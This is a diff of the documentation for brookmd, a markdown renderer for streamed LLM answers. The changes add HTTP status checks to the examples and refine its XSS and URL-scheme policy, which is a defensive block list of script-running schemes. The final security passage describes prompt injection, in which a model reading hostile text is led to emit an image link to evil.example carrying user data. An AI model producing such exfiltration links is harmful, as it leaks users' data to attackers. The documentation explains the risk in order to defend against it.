@@ -42,18 +42,29 @@ import "brookmd/styles.css";
 
 function Chat() {
   const [answer, setAnswer] = useState<Response | null>(null);
-  const ask = async () => setAnswer(await fetch("/api/chat", { method: "POST" }));
+  const [error, setError] = useState("");
+
+  async function ask() {
+    setError("");
+    const response = await fetch("/api/chat", { method: "POST" });
+    if (response.ok) setAnswer(response);
+    else setError(`The request failed with status ${response.status}.`);
+  }
 
   return (
     <main>
       <button onClick={ask}>Ask</button>
-      <BrookMarkdown stream={answer} config={chatDefaults} />
+      <BrookMarkdown stream={answer} config={chatDefaults} onError={(e) => setError(e.message)} />
+      {error && <p role="alert">{error}</p>}
     </main>
   );
 }
 
 createRoot(document.getElementById("root")!).render(<Chat />);
 ```
+
+Keep the `response.ok` check: brookmd renders the body it is given, and the JSON or HTML
+body of a failed request would show as the answer.
 
 If your app already keeps the message as a string that grows, pass that instead:
 
@@ -279,7 +290,10 @@ export async function readAnswer(prompt: string, onText: (text: string) => void,
   that returns the text of one event. The function sees error events too: throw to
   report one.
 - An error event, a status that is not `ok`, or a stream it cannot find text in throws
-  a `StreamError` (an `Error` with `status?` and `type?`). In React it reaches `onError`.
+  a `StreamError` (an `Error` with `status?` and `type?`).
+- `stream` and `pipeFrom` report the same errors, to `onError` and as a rejection, **but only
+  for a `Response` whose type is `text/event-stream`**. Any other body is rendered as
+  markdown whatever its status, so check `response.ok` first or pass `textDeltas(response)`.
 - Text that resumes after a tool call or reasoning starts after a blank line, so that its
   markdown is a block of its own. A `format` function gets no such separators.
 - `textDeltas(response)` can be written inline in JSX: the same response gives the same
@@ -323,7 +337,9 @@ renderer and saved messages are in the page's HTML before any script runs:
 // page.tsx, a Server Component
 import { chatDefaults, initBrook } from "brookmd/server";
 import { BrookMarkdownStatic } from "brookmd/server/react";
-import { Answer } from "./answer"; // "use client", renders <BrookMarkdown fallback={fallback} …>
+// "use client". Renders <BrookMarkdown content={text} streaming={false}
+//   config={chatDefaults} fallback={fallback} />, with the same config as below.
+import { Answer } from "./answer";
 
 export default async function Page() {
   await initBrook();
@@ -449,13 +465,13 @@ worker file and the WASM; the `brookmd/server` figures leave out the WASM. Produ
 <!-- sizes:start (scripts/size.mjs --write) -->
 | | gzip | brotli |
 |---|---|---|
-| `brookmd` | 25.3 kB | 22.6 kB |
+| `brookmd` | 25.7 kB | 23.0 kB |
 | `brookmd/client` | 7.8 kB | 7.0 kB |
-| `brookmd/react` | 24.8 kB | 22.2 kB |
+| `brookmd/react` | 25.2 kB | 22.6 kB |
 | `brookmd/stream` | 4.1 kB | 3.8 kB |
 | `brookmd/stream/react` | 1.4 kB | 1.3 kB |
 | `brookmd/server` | 4.1 kB | 3.7 kB |
-| `brookmd/server/react` | 11.0 kB | 9.8 kB |
+| `brookmd/server/react` | 11.4 kB | 10.1 kB |
 | `brookmd/dom` | 16.5 kB | 14.8 kB |
 | `brookmd/element` | 24.0 kB | 21.5 kB |
 | `brookmd/vue` | 23.3 kB | 20.9 kB |
@@ -464,7 +480,7 @@ worker file and the WASM; the `brookmd/server` figures leave out the WASM. Produ
 | `brookmd/standalone` | 164.2 kB | 139.4 kB |
 | `brookmd/in-process` | 5.4 kB | 4.9 kB |
 | `brookmd/highlight` | 4.8 kB | 4.2 kB |
-| `brookmd/html-to-react` | 3.9 kB | 3.5 kB |
+| `brookmd/html-to-react` | 4.3 kB | 3.8 kB |
 | `brookmd/block-props` | 0.8 kB | 0.7 kB |
 | `brookmd/worker-core` | 1.1 kB | 0.9 kB |
 | `brookmd/enhance` | 5.4 kB | 4.9 kB |
@@ -503,7 +519,9 @@ const handle = mountBrookMarkdown(client, document.getElementById("out")!, {
 });
 
 // Text, an LLM event stream, a ReadableStream or an async iterable of strings:
-await client.pipeFrom(await fetch("/api/chat"));
+const response = await fetch("/api/chat");
+if (!response.ok) throw new Error(`HTTP ${response.status}`); // or its body is rendered
+await client.pipeFrom(response);
 // …or by hand: client.append(delta) as text arrives, then client.finalize().
 
 // Teardown: destroy BOTH — the renderer and the client you created.
@@ -1005,7 +1023,9 @@ event stream is [decoded to its text](#llm-event-streams):
 
 ```ts
 const client = new BrookClient();
-await client.pipeFrom(await fetch("/api/chat")); // streams the body in, then finalizes
+const response = await fetch("/api/chat");
+if (!response.ok) throw new Error(`HTTP ${response.status}`); // or its body is rendered
+await client.pipeFrom(response); // streams the body in, then finalizes
 ```
 
 Pass `onError` to be notified of worker/parse errors and a fatal WASM-init
@@ -2112,7 +2132,7 @@ A `done: false` snapshot was captured mid-stream. Pass the original markdown as
 
 ```ts
 client.hydrate(snapshot, { source: markdownSoFar });
-client.append(nextDelta); // or client.pipeFrom(await fetch("/api/chat"))
+client.append(nextDelta); // or client.pipeFrom(response)
 ```
 
 The parser's internal state cannot be serialized (it is an `Rc` graph, not
@@ -2158,8 +2178,9 @@ brookmd is XSS-safe by default — its HTML output is meant to be injected via
   brookmd's own generated ids (footnote `fn-N`/`fnref-N`, heading slugs) are
   emitted by the renderer and never pass through the sanitizer, so they are
   unaffected. Component-tag props are exempt (see that section).
-- **Images keep `data:image/…` URLs, SVG included**, because a browser does not run
-  scripts in an SVG loaded through `<img>`. The same URL as a link becomes `#`.
+- **Markdown images keep `data:image/…` URLs, SVG included**, because a browser does not
+  run scripts in an SVG loaded through `<img>`. An SVG URL on a link, or on an `<img>`
+  written as raw HTML, becomes `#`.
 - **`htmlToReact` defends in depth**: it drops inline `on*` event-handler
   attributes and runs URL attributes through the same scheme filter. It's
   intended for brookmd's own (already-sanitized) HTML; if you hand it arbitrary
@@ -2242,7 +2263,9 @@ const client = new BrookClient({ config: { allowSchemes: ["file"] } });
 - The **script-executing tier is non-overridable**: `javascript:`, `vbscript:`,
   `data:text/html`, `data:text/javascript`, and the scriptable `data:` media
   types (`data:image/svg`, `data:application/xhtml`, `data:text/xml`, …) stay
-  blocked no matter what you list. Naming one is a silent no-op — the same rule
+  blocked no matter what you list. (One exception, which this setting does not change:
+  a markdown image may be a `data:image/svg` URL, where it runs no script.) Naming one is
+  a silent no-op — the same rule
   as `htmlAllowlist`, where allowlisting `<script>` still cannot re-enable it.
 - Applies uniformly to links, URI autolinks, images, and sanitized URL
   attributes.
@@ -2323,7 +2346,8 @@ brookmd ships **zero runtime dependencies** — `dependencies` and
 `optionalDependencies` in `package.json` are both empty. The parsing core is Rust
 compiled to WebAssembly, reproducibly buildable from `crates/brookmd-core/` via
 `bun run build:wasm`. The package publishes **compiled, non-minified ESM**
-(`dist/*.js` + `.d.ts`); it does not ship raw `.ts`/`.tsx` source.
+(`dist/*.js` + `.d.ts`), with one exception: `dist/standalone.js`, the single file that
+`unpkg` and `jsdelivr` serve, is bundled and minified. No raw `.ts`/`.tsx` source ships.
 
 **Frameworks are optional peers, by design.** `react`, `vue`, `svelte`, and
 `solid-js` are declared as `peerDependencies` with
@@ -2608,7 +2632,7 @@ unmount:
 ```
 
 A `text/event-stream` `Response` from OpenAI, Anthropic, Gemini or the AI SDK is decoded
-for you. Keep `stream` in state: a new identity replaces the document.
+for you. Check `response.ok` first: any other error body is rendered as the answer. Keep `stream` in state: a new identity replaces the document.
 
 **When you need the client** (`outline()`, `getMetrics()`):
 `useBrookStream(stream, options)` or `useBrookMarkdownString(text, options)`, then
@@ -2825,7 +2849,7 @@ Naming none throws. `content`, `streaming`, `config`, `onError` and `fallback` a
 | Prop | Type | Default | Meaning |
 |---|---|---|---|
 | `client` | `BrookClient` | — | Caller-owned client. The component never destroys it. |
-| `stream` | `AsyncIterable<string> \| ReadableStream<Uint8Array> \| Response \| null` | — | The component owns a client and reads the stream. Keep its identity stable. A `text/event-stream` `Response` is decoded. `null` stops reading and keeps the text. |
+| `stream` | `AsyncIterable<string> \| ReadableStream<Uint8Array> \| Response \| null` | — | The component owns a client and reads the stream. Keep its identity stable. A `text/event-stream` `Response` is decoded. Check `response.ok` first: any other error body is rendered. `null` stops reading and keeps the text. |
 | `content` | `string \| null` | — | The whole text so far; only the added part is parsed. Children (text only) are the same, and `content` wins. |
 | `streaming` | `boolean` | — | With `content`: `false` finalizes. Never inferred. |
 | `config` | `ParserConfig` | — | For `stream` and `content`, read once at mount. Alias `streamConfig`. |
@@ -3092,7 +3116,8 @@ useSmoothText(text, { streaming, ...options }): { content, streaming } // brookm
 ```
 
 `textDeltas` throws a `StreamError` (`status?`, `type?`) for an error event, a status that is
-not ok, or a stream with no text it can find. Reasoning and tool calls are skipped.
+not ok, or a stream with no text it can find. `stream` and `pipeFrom` do so only for a
+`text/event-stream` `Response`; another body is rendered whatever its status. Reasoning and tool calls are skipped.
 
 ```ts
 import { enhance, katexEnhancer, mermaidEnhancer, tableToolbar } from "brookmd/enhance";
@@ -3540,10 +3565,17 @@ Full file: [ai-sdk-chat.tsx](../assets/examples/ai-sdk-chat.tsx).
 
 ```tsx
 const [answer, setAnswer] = useState<Response | null>(null);
-const ask = async () => setAnswer(await fetch("/api/chat", { method: "POST" }));
+const ask = async () => {
+  const response = await fetch("/api/chat", { method: "POST" });
+  if (response.ok) setAnswer(response);
+  else setError(`HTTP ${response.status}`);
+};
 
-<BrookMarkdown stream={answer} config={chatDefaults} />;
+<BrookMarkdown stream={answer} config={chatDefaults} onError={(e) => setError(e.message)} />;
 ```
+
+**Keep the `ok` check.** Only an event stream with a failed status reaches `onError`. A JSON
+or HTML error body is rendered as the answer.
 
 To keep the text, or for a format of your own, read it with `textDeltas`:
 
@@ -3580,8 +3612,16 @@ Elsewhere, `smoothText((text, done) => client.setContent(text, { done }))` and c
 **New.** `fallback` shows until the first block arrives, on the server too:
 
 ```tsx
-<BrookMarkdown content={text} fallback={<BrookMarkdownStatic content={text} config={chatDefaults} />} />
+<BrookMarkdown
+  content={text}
+  streaming={false}
+  config={chatDefaults}
+  fallback={<BrookMarkdownStatic content={text} config={chatDefaults} />}
+/>
 ```
+
+Give both the same `config`, or the text changes when the live one takes over. Without
+`streaming={false}` a saved message stays open.
 
 In Next.js render `<BrookMarkdownStatic>` in the Server Component, after
 `await initBrook()`, and pass it down as a prop.
@@ -3960,8 +4000,8 @@ HTML is escaped, dangerous URL schemes are neutralized, and every link is
 
 ## 1. URL policy
 
-Applied uniformly to links, URI autolinks, images, and sanitized URL attributes.
-A blocked URL becomes `#`.
+Applied to links, URI autolinks, images, and sanitized URL attributes. A blocked URL
+becomes `#`. The one difference: a markdown image may be a `data:image/svg` URL.
 
 **Never allowed, non-overridable** — `allowSchemes` cannot re-enable these, the
 same way allowlisting `<script>` cannot re-enable it:
@@ -3970,8 +4010,8 @@ same way allowlisting `<script>` cannot re-enable it:
 - `vbscript:`
 - `data:text/html`
 - `data:text/javascript`
-- the scriptable `data:` media types on the **href** path — `data:image/svg`,
-  `data:application/xhtml`, `data:text/xml`, …
+- the scriptable `data:` media types: `data:application/xhtml`, `data:text/xml`, …, and
+  `data:image/svg` everywhere except in a markdown image
 
 **Overridable-blocked** — currently just `file:`. Re-enable with bare scheme
 names, no colon, matched case-insensitively:
@@ -3988,8 +4028,8 @@ disclosure then becomes the embedder's responsibility.
 outside the built-in blocklist (`vscode:`, `ftp:`, `mailto:`, …) already render
 and are unaffected.
 
-**Images** keep their own allowlist: `http(s)`, `data:image/` (SVG included: a browser
-runs no script in an SVG loaded through `<img>`), and relative paths.
+**Markdown images** also keep `data:image/svg`: a browser runs no script in an SVG loaded
+through `<img>`. On an `<img>` written as raw HTML it is blocked.
 
 **Blocking script is not enough.** Images still load from any origin, and a model that has
 read hostile text can be made to write `![](https://evil.example/?q=<user data>)`. The
